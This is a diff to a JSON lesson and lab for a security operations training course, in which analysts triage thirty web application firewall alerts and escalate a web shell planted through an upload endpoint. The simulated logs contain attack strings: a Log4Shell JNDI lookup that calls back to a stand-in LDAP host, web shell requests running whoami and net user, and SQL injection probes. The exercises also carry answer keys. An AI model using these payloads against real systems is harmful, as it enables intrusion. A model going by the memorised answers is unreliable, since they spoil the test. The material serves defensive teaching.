@@ -41,7 +41,7 @@
  "read": [
   {
    "h": "Cold open",
-   "md": "The WAF logged 30 alerts overnight against the media company's news portal. Twenty-two are `sqlmap` and scanner strings sprayed at pages that don't take parameters. Five are exploit attempts for a framework the site doesn't run. Two are probes against an admin path that returned 404. And one, just one, is a request to an upload endpoint that returned **200**, followed forty seconds later by a GET to `/uploads/media_thumb.aspx` that also returned 200. Twenty-nine alerts are weather. One is a web shell being born."
+   "md": "The WAF logged 30 alerts in one shift against a company's public website. Twenty-two are `sqlmap` and scanner strings sprayed at pages that don't take parameters. Five are exploit attempts for a framework the site doesn't run. Two are probes against an admin path that returned 404. And one, just one, is a request to an upload endpoint that returned **200**, followed forty seconds later by a GET to `/uploads/media_thumb.aspx` that also returned 200. Twenty-nine alerts are weather. One is a web shell being born."
   },
   {
    "h": "Why this matters",
@@ -53,7 +53,7 @@
   },
   {
    "h": "Worked example",
-   "md": "The overnight 30, processed:\n\n```\nPASS 1, applicability: 22 scanner-spray alerts vs non-parameterised pages,\n 5 exploits for a framework we don't run → 27 aggregated into one\n \"enumeration weather\" ticket: source IPs → edge blocklist, no further work.\nPASS 2, attempt vs success: 2 admin-path probes → 404, access log confirms\n 146 bytes returned → closed, aggregated.\nPASS 3, the survivor: POST /api/media/upload → 200 (WAF mode: MONITOR, it\n was never blocked). 40s later GET /uploads/media_thumb.aspx → 200, 612 B.\n Sysmon (EID 1): w3wp.exe spawned cmd.exe ×3 in the next 6 min.\n Egress: server → 185.220.x.x:443, first-ever outbound from this host class.\nVERDICT: TP · High · web shell via unrestricted upload. Evidence packet per\n T8.1 (hash the .aspx, preserve, do NOT delete), escalate to IR with the\n timeline. Tuning note: upload endpoint must move WAF rule to BLOCK mode.\n```"
+   "md": "The 30 alerts, processed:\n\n```\nPASS 1, applicability: 22 scanner-spray alerts vs non-parameterised pages,\n 5 exploits for a framework we don't run → 27 aggregated into one\n \"enumeration weather\" ticket: source IPs → edge blocklist, no further work.\nPASS 2, attempt vs success: 2 admin-path probes → 404, access log confirms\n 146 bytes returned → closed, aggregated.\nPASS 3, the survivor: POST /api/media/upload → 200 (WAF mode: MONITOR, it\n was never blocked). 40s later GET /uploads/media_thumb.aspx → 200, 612 B.\n Sysmon (EID 1): w3wp.exe spawned cmd.exe ×3 in the next 6 min.\n Egress: server → 185.220.x.x:443, first-ever outbound from this host class.\nVERDICT: TP · High · web shell via unrestricted upload. Evidence packet per\n T8.1 (hash the .aspx, preserve, do NOT delete), escalate to IR with the\n timeline. Tuning note: upload endpoint must move WAF rule to BLOCK mode.\n```"
   },
   {
    "h": "Common failure modes",
@@ -69,13 +69,13 @@
   }
  ],
  "task": {
-  "title": "Sort thirty overnight WAF alerts and escalate what got through",
-  "obj": "Every one of the 30 overnight alerts has a disposition, the events that need Incident Response have an escalation with a timeline, and the web team has a finding on WAF mode.",
+  "title": "Sort thirty WAF alerts and escalate what got through",
+  "obj": "Every one of the 30 alerts has a disposition, the events that need Incident Response have an escalation with a timeline, and the web team has a finding on WAF mode.",
   "owner": "Shift Lead",
   "hrs": 2.0,
   "skill": "Triaging web application firewall alerts in passes: applicability first, then attempt against success, then the survivors.",
   "card": {
-   "do": "Search the overnight WAF alerts for American Media Networks to separate the weather from the survivors. Give each survivor a verdict from the request, the server's response and what happened afterwards. Rebuild the timeline of the one that succeeded and write it up.",
+   "do": "Search the last shift's WAF alerts for American Media Networks Corp to separate the weather from the survivors. Give each survivor a verdict from the request, the server's response and what happened afterwards. Rebuild the timeline of the one that succeeded and write it up.",
    "read": "Concepts and Worked example in this chapter, then Common failure modes. The evidence is the table of the 30 WAF alerts, the CMDB extract, the IIS and nginx access logs, Sysmon, netflow and the resolver log.",
    "deliver": "A disposition of all 30 alerts, an escalation packet for Incident Response and a WAF mode finding for the web team."
   },
@@ -131,16 +131,16 @@
   "msg": {
    "at": 2,
    "role": "Client IT Manager",
-   "text": "Morning. I have the overnight report in front of me: 30 WAF alerts on the news portal, and every one says 'detected'. I take that to mean the WAF dealt with them. I am in with the editor at 07:00 and need one line from you now. Can you confirm that all 30 were stopped at the edge and nothing got through?",
+   "text": "Hello. I have the last shift's report in front of me: 30 WAF alerts on the public website, and every one says 'detected'. I take that to mean the WAF dealt with them. I am in with my director at 07:00 UTC and need one line from you now. Can you confirm that all 30 were stopped at the edge and nothing got through?",
    "opt": [
-    "Yes. The WAF detected all 30 at the edge and most are scanner noise, so nothing got through. You can tell the editor that, and I will send the full disposition after triage.",
+    "Yes. The WAF detected all 30 at the edge and most are scanner noise, so nothing got through. You can tell your director that, and I will send the full disposition after triage.",
     "Not yet. The rules are in monitor mode, so 'detected' means the requests went through. 25 are background scanning. Five need the server's response checked, and I will update you after that.",
     "No. In monitor mode nothing is blocked, so all 30 attacks reached your servers and succeeded. I am escalating all 30 to Incident Response now and will call you after the meeting."
    ],
    "ans": 1,
    "why": "The chapter's response-code discipline says 'detected' or 'monitored' means the request went through, so you cannot say the WAF stopped anything. It also says the request only alleges and the response decides, so you cannot say all 30 succeeded either. The honest line is what is known now and what is still being checked.",
    "reasons": [
-    "The client tells the editor nothing got through. If even one of the 30 did, the SOC has put a false statement in the client's mouth and has to take it back.",
+    "The client tells the director nothing got through. If even one of the 30 did, the SOC has put a false statement in the client's mouth and has to take it back.",
     "The client gets a true, bounded line for the meeting and knows a second update is coming. Nothing has to be withdrawn later.",
     "Reaching a server is not the same as succeeding. Most of the 30 were answered with a 404 or an ordinary page, so this floods Incident Response and alarms the client over weather."
    ],
@@ -150,8 +150,8 @@
  "lab": {
   "id": "V1-L9",
   "title": "Lab 1.9: thirty WAF alerts, three real events",
-  "brief": "You will sort 30 overnight WAF alerts into weather and survivors, give the survivors verdicts, reconstruct the one that succeeded and write the escalation and a WAF mode finding. You finish with a disposition of the 30 alerts and an escalation packet.",
-  "dataset": "Written for the platform, summarising the media-waf-30 bundle described in the chapter",
+  "brief": "You will sort the last shift's 30 WAF alerts into weather and survivors, give the survivors verdicts, reconstruct the one that succeeded and write the escalation and a WAF mode finding. You finish with a disposition of the 30 alerts and an escalation packet.",
+  "dataset": "Written for the platform, summarising the WAF queue described in the chapter",
   "artifact": "The 30-alert disposition and the escalation packet",
   "rubric": [
    [
@@ -181,7 +181,7 @@
     "data": [
      {
       "type": "table",
-      "title": "The 30 WAF alerts overnight, one row each (edge-waf-01, 2026-08-05 UTC, all in MONITOR mode)",
+      "title": "The 30 WAF alerts from 00:00 to 05:30 UTC, one row each (edge-waf-01, 2026-08-05, all in MONITOR mode)",
       "h": [
        "alert",
        "rule",
@@ -331,7 +331,7 @@
         "WAF-2216",
         "JNDI-LOOKUP-01",
         "GET",
-        "/search?q=nba+scores",
+        "/search?q=annual+report",
         "192.0.2.88",
         "200",
         "8412"
@@ -359,7 +359,7 @@
         "SCANNER-UA-01",
         "GET",
         "several URIs (21 requests)",
-        "10.50.9.15",
+        "10.39.9.15",
         "200, 400, 404",
         "mixed"
        ],
@@ -404,7 +404,7 @@
         "SQLI-GENERIC-02",
         "POST",
         "/cms/articles/save",
-        "10.50.4.33",
+        "10.39.40.33",
         "200",
         "2311"
        ],
@@ -467,7 +467,7 @@
      {
       "type": "text",
       "title": "CMDB extract",
-      "md": "AMN-WEB-01: Windows Server, IIS, ASP.NET news portal and gallery upload API. AMN-WEB-02: Linux, nginx in front of Tomcat (Java), article search and media search. No Struts, no PHP, no WordPress on either server."
+      "md": "BUD-WEB-11: Windows Server, IIS, ASP.NET company website and gallery upload API. BUD-WEB-12: Linux, nginx in front of Tomcat (Java), article pages and site search. No Struts, no PHP, no WordPress on either server."
      }
     ],
     "ans": [
@@ -523,7 +523,7 @@
      }
     ],
     "how": {
-     "work": "At work, an L1 analyst does this at the start of a morning shift, when the overnight WAF queue has to be cut down to the few alerts worth a full look.",
+     "work": "At work, an L1 analyst does this at the start of a shift, when the WAF queue left by the last one has to be cut down to the few alerts worth a full look.",
      "job": "Type a search that returns every alert that can be closed in one shared ticket, and no other.",
      "cards": [
       {
@@ -571,6 +571,28 @@
       "yes": "OR returns a row when either term is true, so both groups come back. AND, and two terms with nothing between them, keep only the rows where both are true.",
       "no": "Read each option aloud with either or both in place of the joining word. Two terms side by side are joined as if AND stood between them."
      }
+    },
+    "reveal_chart": {
+     "kind": "bars",
+     "unit": "alerts",
+     "bars": [
+      {
+       "label": "Pages that take no input",
+       "value": 19
+      },
+      {
+       "label": "Struts paths, not found",
+       "value": 5
+      },
+      {
+       "label": "PHP and WordPress paths, not found",
+       "value": 1
+      },
+      {
+       "label": "Need a look of their own",
+       "value": 5
+      }
+     ]
     }
    },
    {
@@ -587,21 +609,21 @@
        "severity": "Medium",
        "time": "2026-08-05T04:00:05Z",
        "source": "WAF",
-       "host": "AMN-WEB-01",
+       "host": "BUD-WEB-11",
        "user": "-",
-       "tenant": "amn",
+       "tenant": "american-media-networks-corp",
        "fields": {
         "rule": "SCANNER-UA-01",
         "waf_mode": "MONITOR",
         "action": "detected",
         "requests_in_alert": "21",
-        "source_ip": "10.50.9.15"
+        "source_ip": "10.39.9.15"
        }
       }
      },
      {
       "type": "table",
-      "title": "IIS access log, AMN-WEB-01, 04:00 UTC (first 3 of 21)",
+      "title": "IIS access log, BUD-WEB-11, 04:00 UTC (first 3 of 21)",
       "h": [
        "Time",
        "Source",
@@ -614,7 +636,7 @@
       "r": [
        [
         "04:00:05",
-        "10.50.9.15",
+        "10.39.9.15",
         "GET",
         "/articles.aspx?id=1'",
         "400",
@@ -623,7 +645,7 @@
        ],
        [
         "04:00:06",
-        "10.50.9.15",
+        "10.39.9.15",
         "GET",
         "/login.aspx?user=admin'--",
         "400",
@@ -632,7 +654,7 @@
        ],
        [
         "04:00:07",
-        "10.50.9.15",
+        "10.39.9.15",
         "GET",
         "/uploads/test.aspx",
         "404",
@@ -644,7 +666,7 @@
      {
       "type": "text",
       "title": "Change calendar and asset record",
-      "md": "CHG-5521: weekly authenticated vulnerability scan of the public web estate, source 10.50.9.15 (VULN-SCAN-01), Wednesdays 04:00-04:30 UTC, owner Vulnerability Management. Today is Wednesday. No process creation by w3wp.exe and no new outbound destinations from AMN-WEB-01 between 04:00 and 04:30."
+      "md": "CHG-5521: weekly authenticated vulnerability scan of the public web estate, source 10.39.9.15 (VULN-SCAN-01), Wednesdays 04:00-04:30 UTC, owner Vulnerability Management. Today is Wednesday. No process creation by w3wp.exe and no new outbound destinations from BUD-WEB-11 between 04:00 and 04:30."
      }
     ],
     "tech_opt": [
@@ -662,7 +684,7 @@
       "T1595.002"
      ]
     },
-    "why": "The patterns are real scanning, so the rule was right. The source is the company's own scanner, matches the scheduled change CHG-5521 for this day and time, and the responses are 400s and a 404 with no follow-on activity. It would change if the source were not 10.50.9.15 or the scan ran outside the window.",
+    "why": "The patterns are real scanning, so the rule was right. The source is the company's own scanner, matches the scheduled change CHG-5521 for this day and time, and the responses are 400s and a 404 with no follow-on activity. It would change if the source were not 10.39.9.15 or the scan ran outside the window.",
     "o": "Done when: your verdict says whether the rule was right about the activity and whether the activity was expected, and your escalation choice follows from that.",
     "help": {
      "why": "The same request pattern can be an attack or approved work. Only the source and the calendar tell them apart, so you check both before you spend an escalation.",
@@ -762,22 +784,22 @@
        "severity": "Low",
        "time": "2026-08-05T05:20:14Z",
        "source": "WAF",
-       "host": "AMN-WEB-01",
+       "host": "BUD-WEB-11",
        "user": "j.park",
-       "tenant": "amn",
+       "tenant": "american-media-networks-corp",
        "fields": {
         "rule": "SQLI-GENERIC-02",
         "waf_mode": "MONITOR",
         "action": "detected",
         "matched_text": "SELECT name, email FROM users WHERE id = 1 (inside the 'body' field)",
         "uri": "POST /cms/articles/save",
-        "source_ip": "10.50.4.33"
+        "source_ip": "10.39.40.33"
        }
       }
      },
      {
       "type": "table",
-      "title": "IIS access log, AMN-WEB-01, 05:05-05:21 UTC",
+      "title": "IIS access log, BUD-WEB-11, 05:05-05:21 UTC",
       "h": [
        "Time",
        "Source",
@@ -790,7 +812,7 @@
       "r": [
        [
         "05:05:02",
-        "10.50.4.33",
+        "10.39.40.33",
         "POST",
         "/cms/articles/save",
         "200",
@@ -799,7 +821,7 @@
        ],
        [
         "05:12:47",
-        "10.50.4.33",
+        "10.39.40.33",
         "POST",
         "/cms/articles/save",
         "200",
@@ -808,7 +830,7 @@
        ],
        [
         "05:20:14",
-        "10.50.4.33",
+        "10.39.40.33",
         "POST",
         "/cms/articles/save",
         "200",
@@ -820,7 +842,7 @@
      {
       "type": "text",
       "title": "CMS audit",
-      "md": "Signed in through SSO at 04:58 as j.park (Features desk) from 10.50.4.33, a newsroom workstation. Article 48213, \"When a quote becomes a query: how SQL injection works\", status Draft, saved three times. No process creation by w3wp.exe and no new outbound destinations from AMN-WEB-01 in the window."
+      "md": "Signed in through SSO at 04:58 as j.park (web editor, Communications) from 10.39.40.33, an office workstation. Article 48213, \"When a quote becomes a query: how SQL injection works\", status Draft, saved three times. No process creation by w3wp.exe and no new outbound destinations from BUD-WEB-11 in the window."
      }
     ],
     "tech_opt": [
@@ -836,7 +858,7 @@
      "escalate": false,
      "techniques": []
     },
-    "why": "The words that matched are in the text of an article a signed-in editor is saving from the newsroom network, and every save returned the same normal response. Nothing was attacked. It would change if the request came from outside, or were not a signed-in editor's session.",
+    "why": "The words that matched are in the text of an article a signed-in editor is saving from the office network, and every save returned the same normal response. Nothing was attacked. It would change if the request came from outside, or were not a signed-in editor's session.",
     "o": "Done when: your verdict says whether an attack happened at all, with the evidence for who sent the request and why the rule matched.",
     "help": {
      "why": "A content rule matches text, not intent. Checking what the matched text really was stops you raising an incident over ordinary work, or dismissing a real one.",
@@ -933,9 +955,9 @@
        "severity": "High",
        "time": "2026-08-05T01:48:12Z",
        "source": "WAF",
-       "host": "AMN-WEB-01",
+       "host": "BUD-WEB-11",
        "user": "-",
-       "tenant": "amn",
+       "tenant": "american-media-networks-corp",
        "fields": {
         "rule": "UPLOAD-SCRIPT-01",
         "waf_mode": "MONITOR",
@@ -948,7 +970,7 @@
      },
      {
       "type": "table",
-      "title": "IIS access log, AMN-WEB-01, 01:48-01:54 UTC",
+      "title": "IIS access log, BUD-WEB-11, 01:48-01:54 UTC",
       "h": [
        "Time",
        "Source",
@@ -1004,52 +1026,11 @@
         "402",
         "88"
        ]
-      ],
-      "chart": {
-       "kind": "timeline",
-       "unit": "UTC",
-       "from": "01:47",
-       "to": "01:55",
-       "marks": {
-        "label": "Requests from 203.0.113.45",
-        "items": [
-         {
-          "at": "01:48:12",
-          "label": "POST",
-          "note": "/api/gallery/upload",
-          "hollow": false
-         },
-         {
-          "at": "01:48:51",
-          "label": "GET",
-          "note": "/uploads/cover_resize.aspx",
-          "hollow": false
-         },
-         {
-          "at": "01:49:20",
-          "label": "GET",
-          "note": "/uploads/cover_resize.aspx?c=whoami",
-          "hollow": false
-         },
-         {
-          "at": "01:50:03",
-          "label": "GET",
-          "note": "/uploads/cover_resize.aspx?c=ipconfig+/all",
-          "hollow": false
-         },
-         {
-          "at": "01:53:10",
-          "label": "GET",
-          "note": "/uploads/cover_resize.aspx?c=net+user",
-          "hollow": false
-         }
-        ]
-       }
-      }
+      ]
      },
      {
       "type": "table",
-      "title": "Sysmon, AMN-WEB-01, 01:48-01:54 UTC",
+      "title": "Sysmon, BUD-WEB-11, 01:48-01:54 UTC",
       "h": [
        "Time",
        "Event",
@@ -1091,7 +1072,7 @@
      },
      {
       "type": "table",
-      "title": "Netflow from AMN-WEB-01, 01:00-02:00 UTC",
+      "title": "Netflow from BUD-WEB-11, 01:00-02:00 UTC",
       "h": [
        "Time",
        "Source",
@@ -1104,8 +1085,8 @@
       "r": [
        [
         "01:20:14",
-        "10.50.1.21 (AMN-WEB-01)",
-        "10.50.2.5 (SQL-01)",
+        "10.39.31.21 (BUD-WEB-11)",
+        "10.39.32.5 (SQL-01)",
         "1433",
         "41,220",
         "310,884",
@@ -1113,7 +1094,7 @@
        ],
        [
         "01:54:41",
-        "10.50.1.21 (AMN-WEB-01)",
+        "10.39.31.21 (BUD-WEB-11)",
         "198.51.100.77",
         "443",
         "18,204",
@@ -1140,7 +1121,7 @@
       "T1059.003"
      ]
     },
-    "why": "The upload returned 200 in MONITOR mode, so it was never blocked. 39 seconds later the dropped .aspx file was requested, w3wp.exe then spawned cmd.exe three times with commands from the URL, and AMN-WEB-01 made its first connection in 90 days to a new address. That is a web shell used after a successful upload. It would change only if the file were a known gallery component, which the commands and the egress rule out.",
+    "why": "The upload returned 200 in MONITOR mode, so it was never blocked. 39 seconds later the dropped .aspx file was requested, w3wp.exe then spawned cmd.exe three times with commands from the URL, and BUD-WEB-11 made its first connection in 90 days to a new address. That is a web shell used after a successful upload. It would change only if the file were a known gallery component, which the commands and the egress rule out.",
     "o": "Done when: your verdict rests on all three sources, what was asked, what was answered and what happened next, and you have ticked every technique the logs show.",
     "help": {
      "why": "The WAF only sees the request. A verdict on a web alert needs the response and the aftermath, and this is the class of alert where waiting costs the most.",
@@ -1220,6 +1201,47 @@
       "yes": "The title says a bad source sent traffic. The list is old and the address is now the company's own CDN, so the claim is false and the page views were normal. Nothing needs to go higher.",
       "no": "Ask whether the claim in the title is true today. Check the age of the list against what the asset record says about that address."
      }
+    },
+    "reveal_chart": {
+     "kind": "timeline",
+     "unit": "UTC",
+     "from": "01:47",
+     "to": "01:55",
+     "marks": {
+      "label": "Requests from 203.0.113.45",
+      "items": [
+       {
+        "at": "01:48:12",
+        "label": "POST",
+        "note": "/api/gallery/upload",
+        "hollow": false
+       },
+       {
+        "at": "01:48:51",
+        "label": "GET",
+        "note": "/uploads/cover_resize.aspx",
+        "hollow": false
+       },
+       {
+        "at": "01:49:20",
+        "label": "GET",
+        "note": "/uploads/cover_resize.aspx?c=whoami",
+        "hollow": false
+       },
+       {
+        "at": "01:50:03",
+        "label": "GET",
+        "note": "/uploads/cover_resize.aspx?c=ipconfig+/all",
+        "hollow": false
+       },
+       {
+        "at": "01:53:10",
+        "label": "GET",
+        "note": "/uploads/cover_resize.aspx?c=net+user",
+        "hollow": false
+       }
+      ]
+     }
     }
    },
    {
@@ -1236,9 +1258,9 @@
        "severity": "Medium",
        "time": "2026-08-05T02:30:11Z",
        "source": "WAF",
-       "host": "AMN-WEB-02",
+       "host": "BUD-WEB-12",
        "user": "-",
-       "tenant": "amn",
+       "tenant": "american-media-networks-corp",
        "fields": {
         "rule": "SQLI-GENERIC-02",
         "waf_mode": "MONITOR",
@@ -1250,7 +1272,7 @@
      },
      {
       "type": "table",
-      "title": "nginx access log, AMN-WEB-02, 02:30-02:34 UTC",
+      "title": "nginx access log, BUD-WEB-12, 02:30-02:34 UTC",
       "h": [
        "Time",
        "Source",
@@ -1301,13 +1323,13 @@
      },
      {
       "type": "text",
-      "title": "What happened on AMN-WEB-02 afterwards",
+      "title": "What happened on BUD-WEB-12 afterwards",
       "md": "02:25-02:45: the Tomcat process (PID 1182) created no child processes. Netflow: no new destinations from this host. There are no further requests from 192.0.2.131 after 02:33:50."
      },
      {
       "type": "text",
       "title": "CMDB extract",
-      "md": "AMN-WEB-01: Windows Server, IIS, ASP.NET news portal and gallery upload API. AMN-WEB-02: Linux, nginx in front of Tomcat (Java), article search and media search. No Struts, no PHP, no WordPress on either server."
+      "md": "BUD-WEB-11: Windows Server, IIS, ASP.NET company website and gallery upload API. BUD-WEB-12: Linux, nginx in front of Tomcat (Java), article pages and site search. No Struts, no PHP, no WordPress on either server."
      }
     ],
     "tech_opt": [
@@ -1421,22 +1443,22 @@
        "severity": "High",
        "time": "2026-08-05T03:12:40Z",
        "source": "WAF",
-       "host": "AMN-WEB-02",
+       "host": "BUD-WEB-12",
        "user": "-",
-       "tenant": "amn",
+       "tenant": "american-media-networks-corp",
        "fields": {
         "rule": "JNDI-LOOKUP-01",
         "waf_mode": "MONITOR",
         "action": "detected",
         "header": "User-Agent: ${jndi:ldap://ldap-cb.example:1389/a}",
-        "uri": "GET /search?q=nba+scores",
+        "uri": "GET /search?q=annual+report",
         "source_ip": "192.0.2.88"
        }
       }
      },
      {
       "type": "table",
-      "title": "nginx access log, AMN-WEB-02, 03:12 UTC",
+      "title": "nginx access log, BUD-WEB-12, 03:12 UTC",
       "h": [
        "Time",
        "Source",
@@ -1451,7 +1473,7 @@
         "03:12:40",
         "192.0.2.88",
         "GET",
-        "/search?q=nba+scores",
+        "/search?q=annual+report",
         "200",
         "8412",
         "1204"
@@ -1460,7 +1482,7 @@
         "03:12:55",
         "192.0.2.88",
         "GET",
-        "/search?q=nba",
+        "/search?q=annual",
         "200",
         "8380",
         "61"
@@ -1469,7 +1491,7 @@
      },
      {
       "type": "table",
-      "title": "Netflow from AMN-WEB-02, 03:00-03:30 UTC",
+      "title": "Netflow from BUD-WEB-12, 03:00-03:30 UTC",
       "h": [
        "Time",
        "Source",
@@ -1482,8 +1504,8 @@
       "r": [
        [
         "03:05:02",
-        "10.50.1.22 (AMN-WEB-02)",
-        "10.50.2.8 (DB-02)",
+        "10.39.31.22 (BUD-WEB-12)",
+        "10.39.32.8 (DB-02)",
         "5432",
         "22,016",
         "190,442",
@@ -1491,7 +1513,7 @@
        ],
        [
         "03:12:41",
-        "10.50.1.22 (AMN-WEB-02)",
+        "10.39.31.22 (BUD-WEB-12)",
         "203.0.113.91",
         "1389",
         "412",
@@ -1504,12 +1526,12 @@
       "type": "log",
       "title": "Resolver log",
       "lines": [
-       "2026-08-05T03:12:41Z 10.50.1.22 A ldap-cb.example -> 203.0.113.91"
+       "2026-08-05T03:12:41Z 10.39.31.22 A ldap-cb.example -> 203.0.113.91"
       ]
      },
      {
       "type": "text",
-      "title": "Software on AMN-WEB-02",
+      "title": "Software on BUD-WEB-12",
       "md": "The search service runs on Java 11 with Apache Log4j 2.14.1, taken from last month's software bill of materials. The vulnerability register lists CVE-2021-44228 (Log4Shell) as open on this service: Log4j 2 versions before 2.15.0 act on JNDI lookup strings in the text they log. The Tomcat process (PID 1182) created no child processes between 03:10 and 03:20."
      }
     ],
@@ -1528,7 +1550,7 @@
       "T1190"
      ]
     },
-    "why": "The request itself returned 200 like any search, which hides the point. The server runs a Log4j version that resolves lookups, the lookup took 1.2 seconds against 61 ms for a normal search, and AMN-WEB-02 resolved ldap-cb.example and connected to it on port 1389 one second later, a destination it had never used. The vulnerable logger made the callback. It would change if there were no resolver query or connection, or the version were patched.",
+    "why": "The request itself returned 200 like any search, which hides the point. The server runs a Log4j version that resolves lookups, the lookup took 1.2 seconds against 61 ms for a normal search, and BUD-WEB-12 resolved ldap-cb.example and connected to it on port 1389 one second later, a destination it had never used. The vulnerable logger made the callback. It would change if there were no resolver query or connection, or the version were patched.",
     "o": "Done when: your verdict accounts for the software on the server and for what the server did in the second after the request.",
     "help": {
      "why": "Some exploits leave a normal-looking response. The only sign is what the server does next, so the aftermath check cannot be skipped on a 200.",
@@ -1608,13 +1630,50 @@
       "yes": "The request was real, but the only record of the answer is gone, so nothing shows whether the script ran or was refused. The evidence cannot decide, and the web team can say whether the log can be recovered.",
       "no": "List what the facts prove and what they leave open. Ask whether any record shows what the server answered."
      }
+    },
+    "reveal_chart": {
+     "kind": "timeline",
+     "unit": "UTC",
+     "from": "03:12:35",
+     "to": "03:13:00",
+     "marks": {
+      "label": "WAF-2216, second by second",
+      "items": [
+       {
+        "at": "03:12:40",
+        "label": "Search with the lookup string",
+        "note": "answered in 1,204 ms",
+        "hollow": false
+       },
+       {
+        "at": "03:12:41",
+        "label": "Looks up ldap-cb.example",
+        "note": "resolver log",
+        "hollow": true
+       },
+       {
+        "at": "03:12:41",
+        "label": "Connects to 203.0.113.91",
+        "note": "port 1389, first time in 90 days",
+        "hollow": true
+       },
+       {
+        "at": "03:12:55",
+        "label": "Normal search",
+        "note": "answered in 61 ms",
+        "hollow": false
+       }
+      ],
+      "solidMeans": "the web server's own log",
+      "hollowMeans": "what the server did, from the resolver and Netflow"
+     }
     }
    },
    {
     "n": 7,
     "kind": "fill",
     "pts": 8,
-    "t": "Reconstruct the successful exploitation of AMN-WEB-01 from the logs. Give each value as the logs print it, and the gap as a whole number of seconds.",
+    "t": "Reconstruct the successful exploitation of BUD-WEB-11 from the logs. Give each value as the logs print it, and the gap as a whole number of seconds.",
     "data": [
      {
       "type": "alert",
@@ -1624,9 +1683,9 @@
        "severity": "High",
        "time": "2026-08-05T01:48:12Z",
        "source": "WAF",
-       "host": "AMN-WEB-01",
+       "host": "BUD-WEB-11",
        "user": "-",
-       "tenant": "amn",
+       "tenant": "american-media-networks-corp",
        "fields": {
         "rule": "UPLOAD-SCRIPT-01",
         "waf_mode": "MONITOR",
@@ -1639,7 +1698,7 @@
      },
      {
       "type": "table",
-      "title": "IIS access log, AMN-WEB-01, 01:48-01:54 UTC",
+      "title": "IIS access log, BUD-WEB-11, 01:48-01:54 UTC",
       "h": [
        "Time",
        "Source",
@@ -1699,7 +1758,7 @@
      },
      {
       "type": "table",
-      "title": "Sysmon, AMN-WEB-01, 01:48-01:54 UTC",
+      "title": "Sysmon, BUD-WEB-11, 01:48-01:54 UTC",
       "h": [
        "Time",
        "Event",
@@ -1741,7 +1800,7 @@
      },
      {
       "type": "table",
-      "title": "Netflow from AMN-WEB-01, 01:00-02:00 UTC",
+      "title": "Netflow from BUD-WEB-11, 01:00-02:00 UTC",
       "h": [
        "Time",
        "Source",
@@ -1754,8 +1813,8 @@
       "r": [
        [
         "01:20:14",
-        "10.50.1.21 (AMN-WEB-01)",
-        "10.50.2.5 (SQL-01)",
+        "10.39.31.21 (BUD-WEB-11)",
+        "10.39.32.5 (SQL-01)",
         "1433",
         "41,220",
         "310,884",
@@ -1763,7 +1822,7 @@
        ],
        [
         "01:54:41",
-        "10.50.1.21 (AMN-WEB-01)",
+        "10.39.31.21 (BUD-WEB-11)",
         "198.51.100.77",
         "443",
         "18,204",
@@ -1929,17 +1988,90 @@
       "yes": "The first line writes inv.php. The next line requests it with x=uname, and the third shows sh running uname, so the first command is uname.",
       "no": "Find the line that writes a file and copy its name as printed. Then find the first line where a command is run through that file, and copy the command."
      }
+    },
+    "reveal_chart": {
+     "kind": "timeline",
+     "unit": "UTC",
+     "from": "01:47",
+     "to": "01:56",
+     "marks": {
+      "label": "Requests in, and what the server did",
+      "items": [
+       {
+        "at": "01:48:12",
+        "label": "Upload",
+        "note": "POST /api/gallery/upload",
+        "hollow": false
+       },
+       {
+        "at": "01:48:12",
+        "label": "File created",
+        "note": "cover_resize.aspx, by w3wp.exe",
+        "hollow": true
+       },
+       {
+        "at": "01:48:51",
+        "label": "First request for the file",
+        "note": "39 seconds after the upload",
+        "hollow": false
+       },
+       {
+        "at": "01:49:20",
+        "label": "Request with a command",
+        "note": "whoami",
+        "hollow": false
+       },
+       {
+        "at": "01:49:20",
+        "label": "cmd.exe starts",
+        "note": "whoami, parent w3wp.exe",
+        "hollow": true
+       },
+       {
+        "at": "01:50:03",
+        "label": "Request with a command",
+        "note": "ipconfig /all",
+        "hollow": false
+       },
+       {
+        "at": "01:50:03",
+        "label": "cmd.exe starts",
+        "note": "ipconfig /all, parent w3wp.exe",
+        "hollow": true
+       },
+       {
+        "at": "01:53:10",
+        "label": "Request with a command",
+        "note": "net user",
+        "hollow": false
+       },
+       {
+        "at": "01:53:10",
+        "label": "cmd.exe starts",
+        "note": "net user, parent w3wp.exe",
+        "hollow": true
+       },
+       {
+        "at": "01:54:41",
+        "label": "Connection out",
+        "note": "198.51.100.77, first time in 90 days",
+        "hollow": true
+       }
+      ],
+      "solidMeans": "a request from 203.0.113.45",
+      "hollowMeans": "what BUD-WEB-11 did, from Sysmon and Netflow"
+     }
     }
    },
    {
     "n": 8,
     "kind": "pick",
     "pts": 7,
-    "t": "What do you do with the file the attacker uploaded to AMN-WEB-01?",
+    "t": "What do you do with the file the attacker uploaded to BUD-WEB-11?",
     "data": [
      {
       "type": "text",
-      "title": "State of AMN-WEB-01",
+      "title": "State of BUD-WEB-11",
       "md": "The file is still in the web root. The upload endpoint is still reachable and the WAF rule is still in MONITOR mode. IR has not yet been told."
      }
     ],
@@ -1980,7 +2112,7 @@
       },
       {
        "k": "where",
-       "x": "`State of AMN-WEB-01` lists what is still in place and who has been told.\nRead it for what could happen next if nothing is done.",
+       "x": "`State of BUD-WEB-11` lists what is still in place and who has been told.\nRead it for what could happen next if nothing is done.",
        "on": "data:0"
       },
       {
@@ -2017,7 +2149,7 @@
     "kind": "write",
     "pts": 10,
     "min_words": 60,
-    "t": "Write the escalation packet for IR on the event on AMN-WEB-01. Give your verdict by its name or code, a timeline in UTC (the upload and the WAF mode that let it through, the file, the web server process that started the shells, the address the server then connected to), the state of the evidence, and what you ask IR to do. Name each thing as the logs print it.",
+    "t": "Write the escalation packet for IR on the event on BUD-WEB-11. Give your verdict by its name or code, a timeline in UTC (the upload and the WAF mode that let it through, the file, the web server process that started the shells, the address the server then connected to), the state of the evidence, and what you ask IR to do. Name each thing as the logs print it.",
     "data": [
      {
       "type": "alert",
@@ -2027,9 +2159,9 @@
        "severity": "High",
        "time": "2026-08-05T01:48:12Z",
        "source": "WAF",
-       "host": "AMN-WEB-01",
+       "host": "BUD-WEB-11",
        "user": "-",
-       "tenant": "amn",
+       "tenant": "american-media-networks-corp",
        "fields": {
         "rule": "UPLOAD-SCRIPT-01",
         "waf_mode": "MONITOR",
@@ -2042,7 +2174,7 @@
      },
      {
       "type": "table",
-      "title": "IIS access log, AMN-WEB-01, 01:48-01:54 UTC",
+      "title": "IIS access log, BUD-WEB-11, 01:48-01:54 UTC",
       "h": [
        "Time",
        "Source",
@@ -2102,7 +2234,7 @@
      },
      {
       "type": "table",
-      "title": "Sysmon, AMN-WEB-01, 01:48-01:54 UTC",
+      "title": "Sysmon, BUD-WEB-11, 01:48-01:54 UTC",
       "h": [
        "Time",
        "Event",
